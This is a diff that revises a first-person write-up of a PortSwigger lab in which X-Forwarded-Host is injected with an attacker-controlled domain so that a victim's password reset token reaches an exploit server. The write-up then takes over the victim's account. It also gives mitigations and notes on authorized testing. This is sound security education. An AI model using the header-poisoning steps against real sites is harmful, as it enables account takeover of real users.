@@ -8,13 +8,15 @@
 
 ## 1. Vulnerability Overview
 
-Password Reset Poisoning occurs when an application uses an attacker-controlled HTTP header to construct password reset URLs.
+Password Reset Poisoning occurs when an application uses attacker-controlled HTTP headers to construct password reset URLs.
 
 In this lab, the application trusted the `X-Forwarded-Host` header when generating password reset links.
 
-By supplying an attacker-controlled domain through this header, it was possible to manipulate the reset link sent to the victim.
+By supplying an attacker-controlled domain through this header, I was able to manipulate the reset link sent to the victim.
 
-When the victim clicked the poisoned link, their password reset token was sent to the attacker's Exploit Server, resulting in account takeover.
+When Carlos received the password reset email and clicked the poisoned link, his browser sent a request containing the password reset token to my Exploit Server.
+
+By capturing this token, I was able to reset Carlos's password and take over his account.
 
 ## 2. Source & Sink Identification
 
@@ -24,7 +26,7 @@ When the victim clicked the poisoned link, their password reset token was sent t
 X-Forwarded-Host: attacker-domain.com
 ```
 
-The application accepted the `X-Forwarded-Host` header without properly validating whether it came from a trusted proxy.
+The application accepted the `X-Forwarded-Host` header without properly validating whether it originated from a trusted proxy.
 
 **Sink — Password Reset URL Generation**
 
@@ -65,12 +67,12 @@ username=carlos
 
 **Important Header Difference:**
 
-- `Host`: Identifies the actual destination host receiving the HTTP request.
+- `Host`: Identifies the destination host receiving the HTTP request.
 - `X-Forwarded-Host`: Commonly used by reverse proxies to communicate the original host to backend applications.
 
 I kept the original `Host` unchanged because the request still needed to reach the PortSwigger lab server.
 
-I injected the exploit server's hostname into `X-Forwarded-Host` because the application trusted this value when constructing the password reset URL.
+I injected the Exploit Server hostname into `X-Forwarded-Host` because the application trusted this value when constructing the password reset URL.
 
 I did not include `https://` because `X-Forwarded-Host` expects a hostname, not a complete URL.
 
@@ -84,7 +86,7 @@ I submitted a password reset request for my own account (`wiener`) and captured 
 POST /forgot-password
 ```
 
-This helped identify the request structure and parameter required for password reset.
+This helped identify the request structure and the parameter required for password reset.
 
 ### Step 2 — Poison the Reset URL
 
@@ -96,7 +98,7 @@ X-Forwarded-Host: <exploit-server-domain>
 
 And changed the request body:
 
-```http
+```text
 username=carlos
 ```
 
@@ -108,7 +110,35 @@ HTTP/1.1 200 OK
 
 The response indicated that a password reset email had been requested.
 
-### Step 3 — Capture the Reset Token
+### Step 3 — Victim Receives the Poisoned Email
+
+After processing the request, the application sent a password reset email to Carlos.
+
+The important detail is that I did not need to send Carlos an email manually.
+
+The application's own password reset functionality generated and delivered the email. However, because the application trusted my injected `X-Forwarded-Host` value, the reset link inside the email pointed to my Exploit Server instead of the legitimate application domain.
+
+Conceptually, the victim received a link similar to:
+
+```text
+https://<exploit-server-domain>/forgot-password?temp-forgot-password-token=<reset-token>
+```
+
+### Step 4 — Victim Clicks the Poisoned Link
+
+The lab scenario specifies that Carlos carelessly clicks links in received emails.
+
+After Carlos clicked the reset link, his browser sent an HTTP request to my Exploit Server.
+
+This was the critical part of the attack:
+
+- The victim received the password reset email.
+- The email contained the attacker-controlled reset URL.
+- Carlos clicked the link.
+- His browser requested the URL containing the reset token.
+- The request reached my Exploit Server.
+
+### Step 5 — Capture the Password Reset Token
 
 I opened the Exploit Server and checked its **Access Log**.
 
@@ -119,7 +149,7 @@ GET /forgot-password?temp-forgot-password-token=<captured-token> HTTP/1.1
 User-Agent: Mozilla/5.0 (Victim) ...
 ```
 
-The victim's browser had requested the attacker-controlled domain.
+The `Victim` User-Agent indicated that the request originated from the lab's simulated victim browser.
 
 The reset token was exposed in the URL's query parameter and captured in the Access Log.
 
@@ -129,9 +159,9 @@ The Exploit Server did not have a `/forgot-password` endpoint. However, the inco
 
 Therefore, the 404 response did not prevent token capture.
 
-### Step 4 — Use the Captured Token
+### Step 6 — Use the Captured Token
 
-I copied the captured token and replaced the exploit server's domain with the original lab domain.
+I copied the captured token and replaced the Exploit Server domain with the original lab domain.
 
 The resulting URL followed this structure:
 
@@ -139,9 +169,9 @@ The resulting URL followed this structure:
 https://<lab-domain>/forgot-password?temp-forgot-password-token=<captured-token>
 ```
 
-This allowed me to access the legitimate password reset functionality using Carlos's token.
+This allowed me to access the legitimate password reset functionality using Carlos's captured token.
 
-### Step 5 — Reset Carlos's Password
+### Step 7 — Reset Carlos's Password
 
 I submitted a new password through the password reset form.
 
@@ -168,7 +198,7 @@ Location: /
 
 This indicated that the password reset operation had been accepted.
 
-### Step 6 — Authenticate as Carlos
+### Step 8 — Authenticate as Carlos
 
 I logged in using:
 
@@ -203,12 +233,13 @@ The lab was successfully solved.
 1. Identify the password reset endpoint.
 2. Capture the request using Caido.
 3. Inject an attacker-controlled hostname through `X-Forwarded-Host`.
-4. Request a password reset for Carlos.
-5. Wait for the victim to click the poisoned reset link.
-6. Capture the reset token through the Exploit Server Access Log.
-7. Replace the exploit server's domain with the original application domain.
-8. Use the captured token to reset Carlos's password.
-9. Log in as Carlos and confirm account takeover.
+4. Submit a password reset request for Carlos.
+5. The application sends Carlos a password reset email containing the poisoned link.
+6. Carlos clicks the link, causing his browser to request the attacker-controlled domain.
+7. Capture the reset token from the Exploit Server Access Log.
+8. Replace the attacker-controlled domain with the original application domain.
+9. Use the captured token to reset Carlos's password.
+10. Log in as Carlos and confirm account takeover.
 
 ## 7. Impact
 
@@ -244,31 +275,51 @@ The reverse proxy should remove or overwrite untrusted client-supplied forwardin
 
 **4. Avoid Sensitive Information Leakage**
 
-Ensure reset tokens are never sent to attacker-controlled external domains. Use appropriate referrer policies and avoid unnecessary third-party resources on reset pages.
+Ensure reset tokens are never sent to attacker-controlled external domains. Use appropriate Referrer-Policy settings and avoid unnecessary third-party resources on reset pages.
 
 ## 9. Key Learning Points
 
 - `Host` and `X-Forwarded-Host` serve different purposes.
-- A forwarding header is not automatically trustworthy just because it has an `X-Forwarded` prefix.
+- Forwarding headers are not automatically trustworthy just because they have an `X-Forwarded` prefix.
 - Middleware and reverse proxy configurations can introduce security vulnerabilities.
-- Password reset functionality is an important authentication attack surface.
+- The application itself delivers the poisoned reset email; the attacker manipulates the link inside it.
+- Victim interaction is necessary in this lab because Carlos must click the malicious reset link.
 - Password reset tokens behave like temporary bearer credentials.
 - A 404 response from an attacker-controlled endpoint does not necessarily mean token capture failed.
 - Always validate the impact by completing the password reset and authenticating as the affected account in an authorized test environment.
 
 ## 10. Real-World Testing Notes
 
-During an authorized penetration test:
+A dedicated domain or server is not always necessary during an authorized penetration test.
 
-- Inspect password reset requests manually.
-- Test `X-Forwarded-Host` and other relevant forwarding headers.
-- Observe whether the generated reset URL changes.
-- Use Burp Collaborator, another authorized OAST service, or a controlled HTTP endpoint to observe incoming requests.
-- Check whether sensitive reset tokens are exposed in query strings.
-- Validate account impact using accounts specifically provided or authorized for testing.
+**Option 1 — Burp Collaborator / OAST**
 
-A dedicated domain or server is not always necessary. OAST services can help identify and observe out-of-band interactions.
+- Generate a unique Collaborator payload or OAST hostname.
+- Inject it into `X-Forwarded-Host`.
+- Use an authorized test account and mailbox to trigger the reset flow.
+- Monitor HTTP/DNS interactions.
+- Check whether the incoming request exposes a reset token in its path or query string.
 
-**Reference:**
+**Option 2 — Webhook.site**
+
+- Generate a unique webhook URL.
+- Use its hostname in the relevant header.
+- Trigger the password reset flow using an authorized test account.
+- Inspect incoming HTTP requests and their query parameters.
+
+**Option 3 — Custom HTTP Endpoint**
+
+- Run a small Python HTTP server to receive incoming requests.
+- Expose it through a controlled public endpoint, such as Cloudflare Tunnel.
+- Log incoming paths and query parameters for testing.
+
+**Practical Recommendation:**
+
+For this type of manual testing, Burp Collaborator or another OAST service is usually the simplest starting point. Webhook.site is a convenient alternative for inspecting HTTP requests. A custom Python server is useful when more control over request handling is required.
+
+Only capture and use reset tokens belonging to explicitly authorized test accounts. Do not reset real users' passwords without explicit authorization.
+
+**References:**
 - [PortSwigger — Password reset poisoning via middleware](https://portswigger.net/web-security/authentication/other-mechanisms/lab-password-reset-poisoning-via-middleware)
-- OWASP Web Security Testing Guide — Testing for Weak Password Change or Reset Functionalities
+- [PortSwigger — Password Reset Poisoning](https://portswigger.net/web-security/host-header/exploiting/password-reset-poisoning)
+- [OWASP Web Security Testing Guide](https://owasp.org/www-project-web-security-testing-guide/)
